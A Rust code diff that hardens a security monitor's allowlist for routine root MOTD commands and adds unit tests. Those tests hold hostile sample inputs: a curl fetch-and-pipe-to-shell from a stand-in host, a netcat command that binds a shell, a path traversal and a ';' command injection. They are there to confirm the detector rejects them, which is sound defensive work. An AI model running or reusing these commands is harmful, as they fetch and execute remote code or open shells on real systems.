@@ -36,9 +36,57 @@ fn is_routine_bocal_ssh(activity: &sauron::foreign::Activity) -> bool {
     if activity.user == "bocal" {
         return true;
     }
-    activity.uid == 0
-        && (activity.command.contains("/etc/update-motd.d")
-            || activity.command.contains("landscape-sysinfo"))
+    activity.uid == 0 && is_motd_command(&activity.command)
+}
+
+/// True only when the command *is* one of the MOTD helpers, matched on the
+/// program and its arguments: a command that merely mentions them (`bash -c
+/// 'anything # /etc/update-motd.d'`) does not count.
+fn is_motd_command(command: &str) -> bool {
+    const SHELLS: &[&str] = &[
+        "sh",
+        "/bin/sh",
+        "/usr/bin/sh",
+        "bash",
+        "/bin/bash",
+        "/usr/bin/bash",
+        "dash",
+        "/bin/dash",
+        "/usr/bin/dash",
+    ];
+    const PYTHONS: &[&str] = &["python3", "/usr/bin/python3"];
+    let is_motd_script = |s: &str| {
+        s.strip_prefix("/etc/update-motd.d/").is_some_and(|name| {
+            !name.is_empty()
+                && name
+                    .bytes()
+                    .all(|b| b.is_ascii_alphanumeric() || b == b'-' || b == b'_')
+        })
+    };
+    let is_landscape = |s: &str| matches!(s, "landscape-sysinfo" | "/usr/bin/landscape-sysinfo");
+    let only_flags = |rest: &[&str]| {
+        rest.iter()
+            .all(|a| a.starts_with("--") && !a.contains(['/', ';', '|', '&', '`', '$']))
+    };
+
+    let argv: Vec<&str> = command.split_ascii_whitespace().collect();
+    match argv.as_slice() {
+        [run_parts, rest @ .., dir]
+            if matches!(
+                *run_parts,
+                "run-parts" | "/bin/run-parts" | "/usr/bin/run-parts"
+            ) && matches!(*dir, "/etc/update-motd.d" | "/etc/update-motd.d/") =>
+        {
+            only_flags(rest)
+        }
+        [script, rest @ ..] if is_motd_script(script) => only_flags(rest),
+        [shell, script, rest @ ..] if SHELLS.contains(shell) && is_motd_script(script) => {
+            only_flags(rest)
+        }
+        [tool, rest @ ..] if is_landscape(tool) => only_flags(rest),
+        [py, tool, rest @ ..] if PYTHONS.contains(py) && is_landscape(tool) => only_flags(rest),
+        _ => false,
+    }
 }
 
 impl App {
@@ -574,5 +622,33 @@ impl App {
             _ => unreachable!(),
         }
         Task::none()
+    }
+}
+
+#[cfg(test)]
+mod motd_tests {
+    use super::is_motd_command;
+
+    #[test]
+    fn only_the_motd_helpers_themselves_count() {
+        assert!(is_motd_command("run-parts --lsbsysinit /etc/update-motd.d"));
+        assert!(is_motd_command(
+            "/bin/sh /etc/update-motd.d/50-landscape-sysinfo"
+        ));
+        assert!(is_motd_command("/etc/update-motd.d/00-header"));
+        assert!(is_motd_command(
+            "/usr/bin/python3 /usr/bin/landscape-sysinfo --exclude-sysinfo-plugins=LandscapeLink"
+        ));
+
+        assert!(!is_motd_command(
+            "bash -c curl evil.sh | sh # /etc/update-motd.d"
+        ));
+        assert!(!is_motd_command("/tmp/landscape-sysinfo"));
+        assert!(!is_motd_command("/bin/sh /etc/update-motd.d/../../tmp/x"));
+        assert!(!is_motd_command("run-parts /tmp/x /etc/update-motd.d"));
+        assert!(!is_motd_command(
+            "/bin/sh /etc/update-motd.d/00-header ; id"
+        ));
+        assert!(!is_motd_command("nc -e /bin/sh landscape-sysinfo"));
     }
 }
